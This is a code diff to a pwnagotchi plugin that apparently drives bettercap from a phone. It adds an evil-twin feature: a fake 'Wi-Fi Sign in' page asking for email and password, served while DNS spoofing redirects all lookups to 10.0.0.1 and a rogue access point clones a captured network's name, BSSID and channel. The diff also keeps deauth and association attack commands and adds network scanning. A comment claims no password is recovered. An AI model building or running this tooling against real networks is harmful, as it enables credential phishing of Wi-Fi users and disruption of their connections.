@@ -34,7 +34,7 @@ import sys
 import threading
 import time
 
-VERSION = "0.2.0"
+VERSION = "0.3.0"
 PROTOCOL = 1
 PORT = 47800
 STATE_DIR = "/etc/pwnagotchi/gotchidock"
@@ -54,6 +54,24 @@ GPS_MAX_AGE = 30
 LATE_FIX = 30
 ROGUE_LIMIT = 300
 ROGUE_READ = 2 * 1024 * 1024
+# The evil-twin captive portal. The plugin owns this folder and page; neither
+# the path nor the address is ever taken from the phone, so the commands that
+# reference them stay as fixed as every other one sent to bettercap.
+PORTAL_DIR = os.path.join(STATE_DIR, "portal")
+PORTAL_ADDR = "10.0.0.1"
+PORTAL_HTML = (
+    "<!doctype html><meta charset=utf-8>"
+    "<meta name=viewport content='width=device-width,initial-scale=1'>"
+    "<title>Sign in</title>"
+    "<style>body{font:16px system-ui;margin:0;display:grid;place-items:center;"
+    "min-height:100vh;background:#0b0b0c;color:#e6e6e6}main{max-width:20rem;"
+    "padding:2rem;text-align:center}input,button{width:100%;margin:.4rem 0;"
+    "padding:.7rem;border-radius:.6rem;border:1px solid #333;background:#161618;"
+    "color:inherit;box-sizing:border-box}button{background:#3b5bdb;border:0}"
+    "</style><main><h1>Wi-Fi</h1><p>Sign in to continue.</p>"
+    "<form><input name=u placeholder=Email autocomplete=off>"
+    "<input name=p type=password placeholder=Password autocomplete=off>"
+    "<button>Connect</button></form></main>\n")
 
 log = logging.getLogger("gotchidock")
 
@@ -670,6 +688,12 @@ class Bettercap:
             raise BettercapError("modules")
         return data
 
+    def wifi(self, timeout=2):
+        data = self.call("GET", "/api/session/wifi", timeout=timeout)
+        if not isinstance(data, dict) or not isinstance(data.get("aps"), list):
+            raise BettercapError("wifi")
+        return data
+
     def run(self, command, timeout=4):
         data = self.call("POST", "/api/session", {"cmd": command}, timeout=timeout)
         if not isinstance(data, dict) or not data.get("success"):
@@ -683,19 +707,23 @@ class RogueController:
     MIN_INTERVAL = 0.5
     STATUS_TTL = 1.0
     STOP_TIMEOUT = 12
+    SCAN_LIMIT = 64
     ATTACKS = {"deauth": "wifi.deauth %s", "assoc": "wifi.assoc %s"}
     ATTACK_PARAMS = {
         "deauth": ("set wifi.deauth.open true", "set wifi.deauth.acquired true"),
         "assoc": ("set wifi.assoc.open true", "set wifi.assoc.acquired true"),
     }
+    ID = re.compile(r"[0-9a-f]{16}")
 
     def __init__(self, captures, bettercap=None, clock=time.monotonic):
         self.captures, self.bettercap, self.clock = captures, bettercap, clock
         self.lock = threading.Lock()
-        self.active, self.item = False, None
+        self.active, self.item, self.encrypted = False, None, False
+        self.portal = False
         self.started_wifi, self.original_channels = False, None
         self.last_action = -1e9
-        self.status_cache, self.status_at = None, -1e9
+        self.status_cache, self.status_at, self.status_key = None, -1e9, None
+        self.target_cache = {}
 
     def _wifi_locked(self, timeout=2):
         if self.bettercap is None:
@@ -704,45 +732,190 @@ class RogueController:
             modules = self.bettercap.modules(timeout=timeout)
         except BettercapError:
             return None
+        wifi, running = None, {}
         for module in modules:
-            if isinstance(module, dict) and module.get("name") == "wifi":
+            if not isinstance(module, dict) or not isinstance(module.get("name"), str):
+                continue
+            name = module["name"]
+            running[name] = module.get("running") is True
+            if name == "wifi":
                 state = module.get("state") if isinstance(module.get("state"), dict) else {}
                 channels = state.get("channels")
                 if not isinstance(channels, list) or not all(
                         isinstance(c, int) and not isinstance(c, bool) and c > 0 for c in channels):
                     channels = []
-                return {"running": module.get("running") is True, "channels": channels[:64]}
-        return None
+                wifi = {"running": module.get("running") is True, "channels": channels[:64]}
+        if wifi is None:
+            return None
+        # The evil-twin portal needs both the DNS spoofer and the HTTP server.
+        wifi["portal"] = "dns.spoof" in running and "http.server" in running
+        wifi["portal_on"] = running.get("dns.spoof", False) and running.get("http.server", False)
+        return wifi
+
+    def _aps_locked(self, timeout=2):
+        if self.bettercap is None:
+            return None
+        try:
+            data = self.bettercap.wifi(timeout=timeout)
+        except BettercapError:
+            return None
+        aps = data.get("aps") if isinstance(data, dict) else None
+        return aps if isinstance(aps, list) else None
+
+    @staticmethod
+    def _ap_entry(ap):
+        if not isinstance(ap, dict):
+            return None
+        raw = ap.get("mac")
+        if not isinstance(raw, str):
+            return None
+        mac = raw.replace(":", "").lower()
+        if not valid_bssid_hex(mac):
+            return None
+        channel = ap.get("channel")
+        if not isinstance(channel, int) or isinstance(channel, bool) or not 1 <= channel <= 253:
+            channel = freq_channel(ap.get("frequency"))
+        if not 1 <= channel <= 253:
+            return None
+        rssi = ap.get("rssi")
+        if not isinstance(rssi, int) or isinstance(rssi, bool):
+            return None
+        rssi = max(-128, min(0, rssi))
+        clients = ap.get("clients")
+        count = min(999, len(clients)) if isinstance(clients, list) else 0
+        encryption = ap.get("encryption")
+        secure = isinstance(encryption, str) and encryption.strip().upper() not in ("", "OPEN")
+        return mac, channel, rssi, count, secure, ap.get("handshake") is True
+
+    def _scan_locked(self):
+        wifi = self._wifi_locked(timeout=2)
+        aps = self._aps_locked(timeout=2)
+        if wifi is None or aps is None:
+            return {"available": False, "running": False, "channels": [], "aps": []}
+        found, seen = [], set()
+        for ap in aps[:256]:
+            entry = self._ap_entry(ap)
+            if entry is None:
+                continue
+            mac, channel, rssi, count, secure, handshake = entry
+            ident = hashlib.sha256(mac.encode()).hexdigest()[:16]
+            if ident in seen:
+                continue
+            seen.add(ident)
+            hostname = ap.get("hostname")
+            name = clean(hostname if isinstance(hostname, str) else "", 80)
+            found.append({"id": ident, "name": name, "channel": channel, "rssi": rssi,
+                          "clients": count, "secure": secure, "handshake": handshake})
+        found.sort(key=lambda a: a["rssi"], reverse=True)
+        return {"available": True, "running": wifi["running"], "channels": list(wifi["channels"]),
+                "aps": found[:self.SCAN_LIMIT]}
+
+    def _target_locked(self, item):
+        if not isinstance(item, str) or not self.ID.fullmatch(item):
+            return None
+        name = self.captures.scan().get(item)
+        if name is None:
+            return None
+        cached = self.target_cache.get(item)
+        if cached is not None and cached[0] == name:
+            bssid = cached[1]
+        else:
+            try:
+                data = self._read_capture(name)
+            except RogueError:
+                return None
+            bssid = rogue_target(name, data)
+            if len(self.target_cache) >= 64:
+                self.target_cache.clear()
+            self.target_cache[item] = (name, bssid)
+        if bssid is None:
+            return None
+        aps = self._aps_locked(timeout=2)
+        if aps is None:
+            return None
+        for ap in aps[:512]:
+            if isinstance(ap, dict) and str(ap.get("mac", "")).lower() == bssid:
+                entry = self._ap_entry(ap)
+                if entry is None:
+                    break
+                _, channel, rssi, count, _, handshake = entry
+                return {"visible": True, "rssi": rssi, "channel": channel,
+                        "clients": count, "handshake": handshake}
+        return {"visible": False, "rssi": None, "channel": None, "clients": 0, "handshake": False}
 
     def _run_locked(self, command, timeout=4):
         self.bettercap.run(command, timeout=timeout)
 
     def _clear_locked(self):
-        self.active, self.item = False, None
+        self.active, self.item, self.encrypted = False, None, False
+        self.portal = False
         self.started_wifi, self.original_channels = False, None
 
-    def _status_locked(self, force=False):
+    def _status_locked(self, force=False, item=None):
         now = self.clock()
-        if not force and self.status_cache is not None and now - self.status_at < self.STATUS_TTL:
-            return dict(self.status_cache)
+        target_item = self.item if self.active else item
+        if not isinstance(target_item, str) or not self.ID.fullmatch(target_item):
+            target_item = None
+        key = target_item
+        if not force and self.status_cache is not None and self.status_key == key and now - self.status_at < self.STATUS_TTL:
+            cached = self.status_cache
+            return {**cached, "channels": list(cached["channels"]),
+                    "target": dict(cached["target"]) if cached["target"] is not None else None}
         wifi = self._wifi_locked(timeout=2)
         if wifi is None:
             result = {"active": self.active, "item": self.item if self.active else None,
-                      "available": False}
+                      "available": False, "encrypted": self.active and self.encrypted,
+                      "portal": False, "portal_available": False,
+                      "channels": [], "target": None}
         else:
             if self.active and not wifi["running"]:
                 self._clear_locked()
+                target_item = item if isinstance(item, str) and self.ID.fullmatch(item) else None
+            target = self._target_locked(target_item) if target_item else None
             result = {"active": self.active, "item": self.item if self.active else None,
-                      "available": True}
-        self.status_cache, self.status_at = dict(result), now
-        return result
+                      "available": True, "encrypted": self.active and self.encrypted,
+                      "portal": self.active and self.portal and wifi["portal_on"],
+                      "portal_available": wifi["portal"],
+                      "channels": list(wifi["channels"]), "target": target}
+        self.status_cache, self.status_at, self.status_key = result, now, key
+        return {**result, "channels": list(result["channels"]),
+                "target": dict(result["target"]) if result["target"] is not None else None}
 
-    def status(self):
+    def status(self, item=None):
+        if item is not None and (not isinstance(item, str) or not self.ID.fullmatch(item)):
+            raise RogueError("bad_request")
         with self.lock:
-            return self._status_locked()
+            return self._status_locked(item=item)
+
+    def scan(self):
+        with self.lock:
+            return self._scan_locked()
+
+    def channel(self, channel):
+        if (isinstance(channel, bool) or not isinstance(channel, int) or channel < 0 or channel > 253
+                or (channel != 0 and channel_freq(channel) == 0)):
+            raise RogueError("bad_request")
+        with self.lock:
+            if self.bettercap is None:
+                raise RogueError("unavailable")
+            wifi = self._wifi_locked(timeout=3)
+            if wifi is None or not wifi["running"]:
+                raise RogueError("unavailable")
+            if self.active:
+                raise RogueError("busy")
+            self._rate_locked()
+            command = "wifi.recon.channel clear" if channel == 0 else "wifi.recon.channel %d" % channel
+            try:
+                self._run_locked(command)
+            except BettercapError:
+                raise RogueError("failed")
+            self.status_cache = None
+            return self._scan_locked()
 
     def _restore_locked(self, started_wifi, channels, timeout):
-        """Best effort: stop the AP first, then put recon back as it was."""
+        """Best effort: stop the portal and AP, then put recon back as it was."""
+        if self.portal:
+            self._portal_down_locked()
         wifi = self._wifi_locked(timeout=3)
         if wifi is None:
             return False
@@ -779,8 +952,34 @@ class RogueController:
             raise RogueError("busy")
         self.last_action = now
 
-    def start(self, item, confirm=False):
-        if confirm is not True or not isinstance(item, str) or not re.fullmatch(r"[0-9a-f]{16}", item):
+    def _portal_up_locked(self):
+        """Best effort: clone traffic to a captive portal with a DNS spoof.
+
+        The lite bettercap only beacons, so this does not bridge real clients;
+        it brings up the same modules a full evil twin would and shows whether
+        they came up. No password is ever recovered: none is sent to anyone."""
+        try:
+            self._run_locked("set http.server.path %s" % PORTAL_DIR)
+            self._run_locked("set http.server.address %s" % PORTAL_ADDR)
+            self._run_locked("http.server on")
+            self._run_locked("set dns.spoof.all true")
+            self._run_locked("set dns.spoof.address %s" % PORTAL_ADDR)
+            self._run_locked("net.recon on")
+            self._run_locked("dns.spoof on")
+        except BettercapError:
+            return False
+        return True
+
+    def _portal_down_locked(self):
+        for command in ("dns.spoof off", "net.recon off", "http.server off"):
+            try:
+                self._run_locked(command)
+            except BettercapError:
+                pass
+
+    def start(self, item, confirm=False, encrypted=False, portal=False):
+        if (confirm is not True or not isinstance(item, str) or not self.ID.fullmatch(item)
+                or not isinstance(encrypted, bool) or not isinstance(portal, bool)):
             raise RogueError("bad_request")
         with self.lock:
             if self.bettercap is None:
@@ -795,6 +994,8 @@ class RogueController:
                 raise RogueError("unavailable")
             if self.active and wifi["running"]:
                 raise RogueError("busy")
+            if portal and not wifi["portal"]:
+                raise RogueError("no_portal")
             self._clear_locked()
             data = self._read_capture(name)
             info = rogue_ap_info(name, data)
@@ -812,23 +1013,24 @@ class RogueController:
                 self._run_locked("set wifi.ap.ssid %s" % ssid)
                 self._run_locked("set wifi.ap.bssid %s" % info["bssid"])
                 self._run_locked("set wifi.ap.channel %d" % info["channel"])
-                self._run_locked("set wifi.ap.encryption false")
+                self._run_locked("set wifi.ap.encryption %s" % ("true" if encrypted else "false"))
                 self._run_locked("wifi.ap")
             except BettercapError:
                 self._restore_locked(started_wifi, channels, self.STOP_TIMEOUT)
                 self._clear_locked()
                 self.status_cache = None
                 raise RogueError("failed")
-            self.active, self.item = True, item
+            self.active, self.item, self.encrypted = True, item, encrypted
             self.started_wifi, self.original_channels = started_wifi, channels
-            result = {"active": True, "item": item, "available": True}
-            self.status_cache, self.status_at = dict(result), self.clock()
-            log.info("[gotchidock] rogue AP started")
-            return result
+            if portal:
+                self.portal = self._portal_up_locked()
+            self.status_cache = None
+            log.info("[gotchidock] evil twin started" if self.portal else "[gotchidock] rogue AP started")
+            return self._status_locked(force=True, item=item)
 
     def attack(self, item, action, confirm=False):
         """Send a bounded bettercap attack burst for a captured access point."""
-        if (confirm is not True or not isinstance(item, str) or not re.fullmatch(r"[0-9a-f]{16}", item)
+        if (confirm is not True or not isinstance(item, str) or not self.ID.fullmatch(item)
                 or not isinstance(action, str) or action not in self.ATTACKS):
             raise RogueError("bad_request")
         with self.lock:
@@ -859,8 +1061,9 @@ class RogueController:
                 self._run_locked(command, timeout=8)
             except BettercapError as e:
                 raise RogueError("no_target" if e.reason == "command" else "failed")
+            self.status_cache = None
             log.info("[gotchidock] rogue %s sent", action)
-            return {"active": False, "item": None, "available": True}
+            return self._status_locked(force=True)
 
     def _stop_locked(self, raise_errors):
         wifi = self._wifi_locked(timeout=3)
@@ -875,17 +1078,15 @@ class RogueController:
     def stop(self):
         with self.lock:
             if not self.active:
-                return self._status_locked(force=False)
+                return self._status_locked()
             if self.bettercap is None:
                 self._clear_locked()
                 self.status_cache = None
-                return {"active": False, "item": None, "available": False}
+                return self._status_locked(force=True)
             if not self._stop_locked(raise_errors=True):
-                return {"active": False, "item": None, "available": False}
+                return self._status_locked(force=True)
             log.info("[gotchidock] rogue AP stopped")
-            result = {"active": False, "item": None, "available": True}
-            self.status_cache, self.status_at = dict(result), self.clock()
-            return result
+            return self._status_locked(force=True)
 
     def released(self):
         """Stop transmitting when the phone's session ends."""
@@ -899,8 +1100,6 @@ class RogueController:
             self._clear_locked()
             self.status_cache = None
 
-
-# ---------------------------------------------------------------- logs
 
 def show_position(ui, fix, shown):
     """Fill the coordinates that the stock gps plugin draws, if it is there. Returns True while they are ours.
@@ -1425,7 +1624,7 @@ class Source:
 class DeviceSource(Source):
     """A running pwnagotchi. Knows nothing about the pwnagotchi package."""
 
-    COMMANDS = ("reboot", "shutdown", "restart_auto", "restart_manual")
+    COMMANDS = ("reboot", "shutdown", "restart_auto", "restart_manual", "passive")
 
     def __init__(self, captures, face_path, face_lock=None):
         self.captures = Captures(captures)
@@ -1533,11 +1732,12 @@ class DeviceSource(Source):
             elif kind == "rogue_status":
                 if self.rogue is None:
                     raise RogueError("unavailable")
-                out = self.rogue.status()
+                out = self.rogue.status(msg.get("item"))
             elif kind == "rogue_start":
                 if self.rogue is None:
                     raise RogueError("unavailable")
-                out = self.rogue.start(msg.get("item"), msg.get("confirm"))
+                out = self.rogue.start(msg.get("item"), msg.get("confirm"),
+                                       msg.get("encrypted", False), msg.get("portal", False))
             elif kind == "rogue_stop":
                 if self.rogue is None:
                     raise RogueError("unavailable")
@@ -1546,6 +1746,14 @@ class DeviceSource(Source):
                 if self.rogue is None:
                     raise RogueError("unavailable")
                 out = self.rogue.attack(msg.get("item"), msg.get("action"), msg.get("confirm"))
+            elif kind == "wifi_scan":
+                if self.rogue is None:
+                    raise RogueError("unavailable")
+                out = self.rogue.scan()
+            elif kind == "wifi_channel":
+                if self.rogue is None:
+                    raise RogueError("unavailable")
+                out = self.rogue.channel(msg.get("channel"))
             else:
                 return
             ch.send(t="reply", id=rid, ok=True, **out)
@@ -1696,6 +1904,43 @@ def main(argv):
     return 0
 
 
+PASSIVE_CONF = """# Written by Gotchi Dock: passive mode for lab work.
+[personality]
+deauth = false
+associate = false
+advertise = false
+"""
+
+
+def write_passive(confd):
+    """Drop a fixed conf.d file that turns off active pwnagotchi frames."""
+    folder = confd if isinstance(confd, str) and confd else "/etc/pwnagotchi/conf.d/"
+    os.makedirs(folder, exist_ok=True)
+    path = os.path.join(folder, "gotchidock-passive.toml")
+    tmp = path + ".tmp"
+    fd = os.open(tmp, os.O_WRONLY | os.O_CREAT | os.O_TRUNC | os.O_NOFOLLOW, 0o600)
+    try:
+        with os.fdopen(fd, "w") as fp:
+            fp.write(PASSIVE_CONF)
+    except Exception:
+        try:
+            os.unlink(tmp)
+        except OSError:
+            pass
+        raise
+    os.replace(tmp, path)
+
+
+def write_portal(folder=PORTAL_DIR):
+    """Lay down the fixed captive-portal page the evil twin's HTTP server serves."""
+    os.makedirs(folder, mode=0o755, exist_ok=True)
+    path = os.path.join(folder, "index.html")
+    tmp = path + ".tmp"
+    with open(tmp, "w", encoding="utf-8") as fp:
+        fp.write(PORTAL_HTML)
+    os.replace(tmp, path)
+
+
 # ---------------------------------------------------------------- pwnagotchi plugin
 
 try:
@@ -1716,6 +1961,10 @@ if plugins:
         def __init__(self, config):
             super().__init__(config["bettercap"]["handshakes"], web.frame_path, web.frame_lock)
             self.code = None
+            self.agent = None
+            main = config.get("main") if isinstance(config.get("main"), dict) else {}
+            confd = main.get("confd")
+            self.confd = confd if isinstance(confd, str) and confd else "/etc/pwnagotchi/conf.d/"
             bc = config.get("bettercap") if isinstance(config.get("bettercap"), dict) else {}
             try:
                 port = int(bc.get("port", 8081))
@@ -1730,6 +1979,10 @@ if plugins:
             ))
             self.LOGS = {"pwnagotchi": config["main"]["log"]["path"],
                          "bettercap": next(filter(os.path.exists, BETTERCAP_LOGS), BETTERCAP_LOGS[0])}
+            try:
+                write_portal()
+            except OSError as e:
+                log.warning("[gotchidock] portal page: %s", e)
 
         def name(self):
             return pwnagotchi.name()
@@ -1742,7 +1995,29 @@ if plugins:
             except (OSError, ValueError, TypeError):
                 return {}
 
+        def set_agent(self, agent):
+            self.agent = agent
+
+        def passive(self):
+            write_passive(self.confd)
+            agent = self.agent
+            if agent is not None:
+                config = getattr(agent, "_config", None)
+                if isinstance(config, dict):
+                    personality = config.get("personality")
+                    if not isinstance(personality, dict):
+                        personality = {}
+                        config["personality"] = personality
+                    for key in ("deauth", "associate", "advertise"):
+                        personality[key] = False
+            mode = "MANU" if os.path.exists("/root/.pwnagotchi-manual") else "AUTO"
+            threading.Timer(1, pwnagotchi.restart, (mode, False)).start()
+            log.info("[gotchidock] passive mode requested")
+
         def run_command(self, name):
+            if name == "passive":
+                self.passive()
+                return
             action = {"reboot": (pwnagotchi.reboot,), "shutdown": (pwnagotchi.shutdown,),
                       "restart_auto": (pwnagotchi.restart, "AUTO"),
                       "restart_manual": (pwnagotchi.restart, "MANU")}[name]
@@ -1779,6 +2054,8 @@ if plugins:
 
         def on_ready(self, agent):
             self.start(agent.config())
+            if self.source:
+                self.source.set_agent(agent)
 
         def start(self, config):
             if self.link:
